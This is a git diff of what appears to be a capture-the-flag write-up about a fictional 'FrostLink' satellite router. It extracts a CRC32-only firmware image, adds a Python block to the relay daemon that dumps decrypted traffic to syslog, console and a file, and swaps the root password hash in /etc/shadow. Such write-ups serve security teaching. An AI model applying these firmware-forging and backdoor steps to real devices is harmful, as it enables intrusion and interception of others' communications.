@@ -32,8 +32,7 @@ To gain command-line diagnostic access, follow these steps:
 
 We can use `xxd` or a tool like [HexEdit](https://hexed.it/) to have a closer look at [the firmware file](Assets/firmware_arm.1.2.4.bin), and two magic numbers jump out:
 
-
-
+<img width="614" height="109" alt="Screenshot 2026-12-27 122221" src="https://github.com/user-attachments/assets/6e9acc54-e28d-4436-893e-796c274f8321" />
 
 - `46 52 53 54` = **`FRST`** at offset `0x00` — a custom FrostLink wrapper.
 - `68 73 71 73` = **`hsqs`** at offset `0x10` — the little-endian [SquashFS](https://en.wikipedia.org/wiki/SquashFS) superblock magic (`0x73717368`).
@@ -67,18 +66,140 @@ MATCH
 
 **There it is!  The image is "validated" by a plain CRC32 of the payload.** There is no cryptographic signature. Anyone who can read the firmware can also forge a new one — recompute the CRC32 and the device will trust it. *That is the vulnerability the hint pointed at.*
  
-Next we need to extract the SquashFS portion from the .bin file (i.e. by dropping the 16 bit header)
+Next we need to extract the SquashFS portion from the .bin file (i.e. by dropping the 16 bit header) - we can simply delete the first 16 bits in HexEdit and download the resulting file.  We can extract the contents using the `unsquashfs` command in Linux:
+
+```bash
+unsquashfs -d rootfs /mnt/Downloads/frostlink-fw-v2.2.3_squashfs
+```
+
+This creates a directory named `rootfs` with all the files that compose the original firmware file.  Looking around through this directory we quickly find `/opt/frostlink` which sounds interestign and contains the following files:
+
+```bash
+cd rootfs/opt/frostlink
+ls -la
+#  frostlinkd            <- the relay daemon (Python)
+#  frostlink_proto.py    <- the FLNK packet codec
+#  uplink.key            <- 32-byte AES-256 key  (!!)
+#  satellite.conf        <- listen port 9477, sat_id FL-00147
+#  clients.conf          <- downlink roster (jfrost-tablet, icecam-07, thermostat-b2, "ALL")
+#  announce-mgmt-ip
+```
+
+The first few lines of `frostlink_proto.py` conveniently gives us the format of the Frostlink protocol:
+
+```
+"""FrostLink Protocol (FLNK) codec used by frostlinkd.
+
+Wire format:
+    0x00  4   Magic "FLNK"
+    0x04  2   Version (LE uint16, currently 1)
+    0x06  2   Msg type (LE uint16: 0x01 telemetry, 0x02 command, 0x03 beacon)
+    0x08  8   Timestamp (unix epoch, LE uint64)
+    0x10  16  IV (random per packet)
+    0x20  ..  Ciphertext: AES-256-CBC(key=uplink.key, iv=above) of a JSON
+              payload, PKCS#7 padded
+```
+
+The `frostlinkd` daemon listens on the satellite uplink, **decrypts each packet with `uplink.key`**, reads the inner `recipient`, and forwards it to downlink clients (`"ALL"` = everyone). The key being a static file *inside the firmware* means whoever has the firmware can decrypt the feed. But the beacon *content* is live satellite traffic — it isn't stored in the image — so we need the router running and leaking plaintext.
+
+To achieve this we need to patch `frostlinkd` so that, right after it decrypts a packet, it dumps the cleartext JSON to `/dev/console`, syslog, and `/tmp/frostlink_broadcast.json`. Also set a **known root password** in `/etc/shadow`.
+
+Open `rootfs/opt/frostlink/frostlinkd` and find the `handle()` method and insert the 'dump' block:
+ 
+```python
+    def handle(self, datagram: bytes, out: socket.socket) -> None:
+        """Decode one inbound packet and forward it to its recipient(s).
+        
+        Re-encrypts with a fersh IV so the downloink ciphertext differs from
+        the uplink even for an identical payload.
+        """
+        try:
+            pkt = proto.decode(self.key, datagram)
+        except proto.ProtocolError as e:
+            log.warning("dropping uplink packet: %s", e)
+            return
+        self.rx += 1
+
+        # INTERCEPT PAYLOAD — dump every decrypted packet in the clear
+        try:
+            import json as _json
+            _line = "FROSTLINK-BROADCAST %s" % _json.dumps(pkt.payload)
+            log.warning(_line)                                   # -> syslog / logread
+            try:
+                with open("/dev/console", "w") as _c:            # -> serial console
+                    _c.write(_line + "\n")
+            except OSError:
+                pass
+            with open("/tmp/frostlink_broadcast.json", "a") as _f:
+                _f.write(_json.dumps(pkt.payload) + "\n")         # -> file we can 'cat'
+        except Exception as _e:
+            log.warning("broadcast-dump error: %s", _e)
+        # END INTERCEPT
+
+        targets = self._resolve(pkt.recipient)
+        if not targets:
+            log.debug("no downlink route for recipient %r", pkt.recipient)
+            return
+
+        for addr in targets:
+            relayed = proto.encode(
+                self.key, pkt.msg_type, pkt.payload, timestamp=pkt.timestamp
+            )
+            out.sendto(relayed, addr)
+            self.tx += 1
+        log.debug("relayed type=0x%02x recipient=%s -> %d client(s)",
+                  pkt.msg_type, pkt.recipient, len(targets))
+```
 
 
-Unpacking the SquashFS (`unsquashfs`) reveals an OpenWrt 24.10 rootfs with `/opt/frostlink/`:
-- `frostlinkd` — a satellite **relay** daemon. Receives **FLNK** packets, decrypts each with a **static AES-256 key**, reads the inner `recipient`, re-encrypts, and forwards to downlink clients.
-- `uplink.key` — the 32-byte AES-256 key, **baked into the firmware**.
-- `frostlink_proto.py` — the wire format: `FLNK` magic · ver · msg_type (`0x03` = beacon) · timestamp · 16-byte IV · AES-256-CBC(JSON), PKCS#7.
-- `clients.conf` — downlink roster; `recipient: "ALL"` fans a packet out to everyone.
+Next we need to plant a known root password.  By digging around the extracted filesystem a bit further we find that the firmware ships with [Dropbear SSH](https://matt.ucc.asn.au/dropbear/dropbear.html).  It's config file (in `/etc/config/dropbear` tells us that `option RootPasswordAuth 'on'`  which means that the router accepts password-based SSH logins for the `root` user.  The password for the `root` user (or rather - its hash) is stored in `/etc/shadow` and dropbear compares the user input to the password stored in this file.  Therefore we can simply change the password hash in `/etc/shadow` to the hash of a password we know
 
-The beacon content isn't in the firmware — it's **live satellite traffic**, so we need the router running and leaking plaintext.
+```bash
+└─$ cat ~/rootfs/etc/config/dropbear 
+config dropbear
+        option PasswordAuth 'on'
+        option RootPasswordAuth 'on'
+        option Port '22'
+        # No `option Interface` — listen on all interfaces. The stock default binds
+        # only 'lan', which this platform doesn't have (management is 'mgmt'/eth0).
 
-We need to patch `frostlinkd` so that, right after it decrypts a packet, it dumps the cleartext JSON to `/dev/console`, syslog, and `/tmp/frostlink_broadcast.json`. Also set a **known root password** in `/etc/shadow` (dropbear already allows `RootPasswordAuth`). Then repackage:
+└─$ sudo cat ~/rootfs/etc/shadow
+root:$6$qVZCMSoHwpYoeCTA$SnSWphpSsicPajM4S6JT4SouEOEkwHYznkw4GbsAtroJl5Gy0T4BKhnrJvyvkxKD4Ym07aXDqmWO1SYsaIE5U0:0:0:99999:7:::
+daemon:*:0:0:99999:7:::
+ftp:*:0:0:99999:7:::
+network:*:0:0:99999:7:::
+nobody:*:0:0:99999:7:::
+ntp:x:0:0:99999:7:::
+dnsmasq:x:0:0:99999:7:::
+logd:x:0:0:99999:7:::
+ubus:x:0:0:99999:7:::
+ntp:x:0:0:99999:7:::
+dnsmasq:x:0:0:99999:7:::
+logd:x:0:0:99999:7:::
+ubus:x:0:0:99999:7:::
+                                                                                                                                                                                                                                           
+└─$ openssl passwd -6 'frostlink'  # '-6' indicates a  SHA-512 crypt which matches the $6$ format in the original /etc/shadow file
+$6$yx1jgY9CIfGq2EQp$M6LXSVBRvRps7T51QZBB06pzu2luvOdjIDYhJZ50ZqTyfJPk1qRIsrhiXOKj8O3eE93Z62kw5O8KIovtd9g0.1
+                                                                                                                                                                                                                                           
+└─$ sudo nano ~/rootfs/etc/shadow
+                                                                                                                                                                                                                                           
+└─$ sudo cat ~/rootfs/etc/shadow
+root:$6$yx1jgY9CIfGq2EQp$M6LXSVBRvRps7T51QZBB06pzu2luvOdjIDYhJZ50ZqTyfJPk1qRIsrhiXOKj8O3eE93Z62kw5O8KIovtd9g0.1:0:0:99999:7:::
+daemon:*:0:0:99999:7:::
+ftp:*:0:0:99999:7:::
+network:*:0:0:99999:7:::
+nobody:*:0:0:99999:7:::
+ntp:x:0:0:99999:7:::
+dnsmasq:x:0:0:99999:7:::
+logd:x:0:0:99999:7:::
+ubus:x:0:0:99999:7:::
+ntp:x:0:0:99999:7:::
+dnsmasq:x:0:0:99999:7:::
+logd:x:0:0:99999:7:::
+ubus:x:0:0:99999:7:::
+```
+
+
 
 ```bash
 mksquashfs build_rootfs new.squashfs -comp xz -b 262144 -noappend -all-root
